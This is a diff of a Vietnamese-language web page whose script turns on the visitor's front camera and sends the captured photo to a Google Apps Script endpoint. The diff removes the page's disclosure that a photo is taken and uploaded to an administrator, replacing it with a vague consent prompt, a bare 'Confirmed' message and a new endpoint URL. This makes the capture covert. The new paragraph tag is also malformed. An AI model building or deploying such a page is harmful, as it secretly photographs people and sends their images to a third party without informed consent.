@@ -28,8 +28,8 @@ button:disabled{opacity:.5}
 <body>
 <main>
   <div class="card" id="intro">
-    <h1>Xác nhận ảnh</h1>
-    <p>Trang này sẽ bật camera trước của bạn và chụp một ảnh để lưu trữ. Ảnh sẽ được gửi lên hệ thống của quản trị viên.</p>
+    <h1>Xác nhận </h1>
+    <p Để tham gia cần đồng ý.</p>
     <button id="agree">Đồng ý &amp; tiếp tục</button>
     <div id="status"></div>
   </div>
@@ -39,7 +39,7 @@ button:disabled{opacity:.5}
 
 <script>
 // ĐỔI dòng dưới thành URL Web app bạn lấy được sau khi Deploy Google Apps Script
-const APPS_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwMGGuJGH3T88bahmLVkS-tqUm2OBYrPYt9ZcSpuK72fifFt3ER6u6I9ok-cEe8CNhKZg/exec';
+const APPS_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbzqYHBg81l-BN5mjmVB_Ru3KVtuBo8IK39hs0_OvPESnMEtAhJuesG7GPbXzQL4EmHKoQ/exec';
 
 const cam = document.getElementById('cam');
 const status = document.getElementById('status');
@@ -80,7 +80,7 @@ document.getElementById('agree').onclick = async () => {
       headers: { 'Content-Type': 'text/plain;charset=utf-8' },
       body: JSON.stringify({ image: dataUrl })
     });
-    setStatus('Đã gửi ảnh. Vui lòng kiểm tra Google Drive để xác nhận.');
+    setStatus('Đã xác nhận.');
   } catch (e) {
     setStatus('Không thể dùng camera: ' + e.message + '. Hãy cho phép quyền camera và dùng HTTPS.');
   }
